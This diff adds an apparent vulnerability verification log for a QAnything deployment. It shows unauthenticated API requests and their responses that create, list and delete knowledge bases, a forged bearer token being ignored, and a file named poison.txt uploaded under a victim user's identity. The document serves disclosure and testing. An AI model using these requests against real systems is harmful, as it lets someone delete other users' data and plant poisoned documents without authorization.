@@ -1,0 +1,37 @@
+# QAnything live-deployment verification (2026-12-11)
+
+Target: netease-youdao/QAnything master (cloned 2026-12-11), backend image
+`qanything-linux:v1.5.1`, CPU mode, MySQL 8.4 + Milvus 2.4.8 + Elasticsearch 8.13.2.
+Service reachable on port 8777 with no credentials.
+
+Verbatim observations recorded during the live run:
+
+```
+# 1. create a KB with no credentials
+POST /api/local_doc_qa/new_knowledge_base {"user_id":"aliceA","user_info":"1001",...}
+-> {"code":200,"msg":"success create knowledge base KB9ec9b9f3...","data":{"kb_id":"KB9ec9b9f376ad4bdd9fc172f5e85bca3b_240625",...}}
+
+# 2. list it, still with no credentials
+POST /api/local_doc_qa/list_knowledge_base
+-> {"code":200,"data":[{"kb_id":"KB9ec9b9f376ad4bdd9fc172f5e85bca3b_240625","kb_name":null}]}
+
+# 3. same call with a forged bearer token -> identical response (header ignored)
+Authorization: Bearer forged-token-xyz
+-> {"code":200,"data":[{"kb_id":"KB9ec9b9f376ad4bdd9fc172f5e85bca3b_240625",...}]}
+
+# 4. delete it, no credentials
+POST /api/local_doc_qa/delete_knowledge_base
+-> {"code":200,"msg":"Knowledge Base ['KB9ec9b9f376ad4bdd9fc172f5e85bca3b_240625'] delete success"}
+-> list again: {"code":200,"data":[]}
+
+# 5. act as a victim: create a KB in the victim's name and plant a file
+POST /api/local_doc_qa/new_knowledge_base {"user_id":"victimUser","user_info":"1234"}
+-> 200, kb_id=KB913561ca...
+POST /api/local_doc_qa/upload_files -F files=@poison.txt -F user_id=victimUser -F user_info=1234 -F kb_id=KB913561ca...
+-> {"code":200,"msg":"success...","data":[{"file_id":"bd46dbfa8a8f44b3b38743ad1c5cd796","file_name":"poison.txt","bytes":60}]}
+(victim's list_knowledge_base shows the new KB; list_files shows poison.txt, stored under
+ .../QANY_DB/content/victimUser__1234/KB913561ca.../poison.txt)
+
+# 6. non-existent user
+-> http=200 {"code":200,"data":[]}   (not 401/403)
+```
